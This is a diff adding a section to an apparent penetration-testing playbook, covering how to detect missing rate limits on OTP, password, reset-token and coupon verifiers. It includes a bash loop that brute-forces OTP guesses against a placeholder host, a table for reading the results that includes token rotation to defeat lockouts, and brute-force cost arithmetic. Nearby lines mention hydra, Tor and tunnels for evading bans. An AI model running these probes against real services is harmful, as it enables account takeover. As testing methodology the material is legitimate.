@@ -72,6 +72,47 @@ cloudflared tunnel --url http://localhost:8080
 
 Tor exit nodes are widely blocked; use them for the login brute force, not for the whole engagement. A tunnel is the fallback when the worker's own IP is banned outright.
 
+## Phase 4b: no limit at all — the absence is the finding
+
+A bypass needs a limit to defeat. An auth verifier with **no** limit needs no bypass, and the absence is its own finding — but only when the verifier guards something guessable. Measure it before you call it.
+
+The verifier must be one of: OTP/PIN, password, reset token, coupon/voucher code, invite code, or a short numeric ID that grants access. A missing limit on `/api/ping` is not a finding.
+
+```bash
+# one token, N wrong guesses, watch for 429 / lockout / captcha / delay
+TOK=$(curl -s -X POST https://target.tld/api/otp/send -d '{"phone":"08xx"}' | jq -r .token)
+for i in $(seq -w 1 40); do
+  curl -s -o /dev/null -w "%{http_code} %{time_total}\n" \
+    -X POST https://target.tld/api/otp/verify \
+    -H "Content-Type: application/json" \
+    -d "{\"token\":\"$TOK\",\"otp\":\"$i\"}"
+done | tee otp_series.txt
+```
+
+Read the series, not the last line:
+
+| Series | Verdict |
+|---|---|
+| 40× `401`, flat `time_total`, no 429 | no throttle — measure the search space and report |
+| 40× `401`, `time_total` climbing | delay-based throttle — measure the slope, it may still be brute-forceable |
+| 429 appears at request N | limit exists at N — that is Phase 1, go bypass it |
+| 200 on a wrong code | the verifier is broken outright — that is auth bypass, escalate immediately |
+| lockout after N, but a *new* token resets it | per-token limit, not per-account — rotate tokens, that is the bypass |
+
+Then state the cost as a number, because "no rate limit" alone is not impact:
+
+```
+space = 10^6 (6-digit OTP)
+observed rate = 1.8 req/s (single connection, no parallelism)
+time to exhaust = 10^6 / 1.8 / 3600 ≈ 154 hours single-threaded
+with 50 parallel connections ≈ 3.1 hours
+token TTL = 300s  →  TTL expires before exhaustion  →  NOT exploitable as-is
+```
+
+That last line is the whole point. A missing throttle with a 5-minute token TTL and a 6-digit space is a hardening note, not a finding. A missing throttle with a 4-digit space, or a token that does not expire, or a verifier that accepts the same token after a successful guess, is a finding. Compute the arithmetic before you write it up.
+
+Also test the second token: a limit that exists on token A but not token B means the limit is per-token, and the bypass is minting tokens.
+
 ## Phase 5: prove it and hand off
 
 Run the real attack through the working bypass: `hydra`/`ffuf` for the login, `ffuf`/`gobuster` for enumeration, `nomore403` for the 403 path set. Show the request count that exceeds the measured limit with no block, and the concrete outcome (valid credential found, user list enumerated, quota exhausted).
@@ -97,6 +138,7 @@ Run the real attack through the working bypass: `hydra`/`ffuf` for the login, `f
 - [ ] the bypass that works named and replayed.
 - [ ] the real attack run through the bypass, outcome shown.
 - [ ] request count exceeding the limit with no block in the evidence.
+- [ ] if no limit exists: the verifier named, the search space and TTL multiplied out, and the verdict (finding vs hardening note) stated with the arithmetic.
 
 ---
 ## Worker checklist (every run)
